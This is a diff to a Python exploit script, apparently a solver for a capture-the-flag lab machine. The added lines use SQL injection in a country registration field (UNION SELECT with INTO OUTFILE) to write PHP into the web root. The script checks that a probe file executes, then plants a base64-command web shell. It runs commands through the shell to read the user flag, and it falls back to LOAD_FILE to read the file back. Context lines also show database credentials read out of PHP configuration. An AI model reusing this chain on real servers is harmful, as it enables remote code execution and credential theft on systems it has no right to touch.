@@ -59,6 +59,14 @@ def php_command(webshell: str, command: str) -> str:
     return body
 
 
+def write_php(filename: str, source: str) -> None:
+    country = (
+        "NoRegisteredCountry' UNION SELECT 0x" + source.encode().hex()
+        + " INTO OUTFILE '/var/www/html/" + filename + "'-- -"
+    )
+    register(country)
+
+
 def main() -> None:
     host = urllib.parse.urlsplit(BASE).hostname
     if not host:
@@ -90,18 +98,29 @@ def main() -> None:
     db_password = password_match.group(1)
     print("PASS: genuine MariaDB FILE privilege -> LOAD_FILE -> PHP config credential disclosure", flush=True)
 
+    php_probe = "validation-php-probe-" + secrets.token_hex(6) + ".php"
+    write_php(php_probe, '<?php echo "VALIDATION_PHP_EVALUATED"; ?>')
+    probe_status, probe_body = request("/" + php_probe)
+    if probe_status != 200 or probe_body.strip() != "VALIDATION_PHP_EVALUATED":
+        raise RuntimeError(
+            "simple database-written PHP did not execute: "
+            + f"HTTP {probe_status}, body={probe_body[:300]!r}"
+        )
+    print("PASS: MariaDB INTO OUTFILE -> real PHP-FPM executes a new PHP file", flush=True)
+
     webshell = "validation-" + secrets.token_hex(8) + ".php"
     php_source = '<?php echo shell_exec(base64_decode($_GET["c"] ?? "")); ?>'
-    hex_source = php_source.encode().hex()
-    outfile_country = (
-        "NoRegisteredCountry' UNION SELECT 0x" + hex_source
-        + " INTO OUTFILE '/var/www/html/" + webshell + "'-- -"
-    )
-    register(outfile_country)
-
+    write_php(webshell, php_source)
     status, shell_page = request("/" + webshell)
     if status != 200 or "<?php" in shell_page:
-        raise RuntimeError("database-written PHP was not handled by the real PHP-FPM route")
+        source_page = register(
+            "Belgium' UNION SELECT LOAD_FILE('/var/www/html/" + webshell + "')-- -"
+        )
+        generated_source = extract_list_items(source_page)
+        raise RuntimeError(
+            "database-written PHP command endpoint failed: "
+            + f"HTTP {status}, body={shell_page[:300]!r}, source={generated_source[:500]!r}"
+        )
     foothold = php_command(
         webshell,
         "id -un; cat /home/htb/user.txt; "
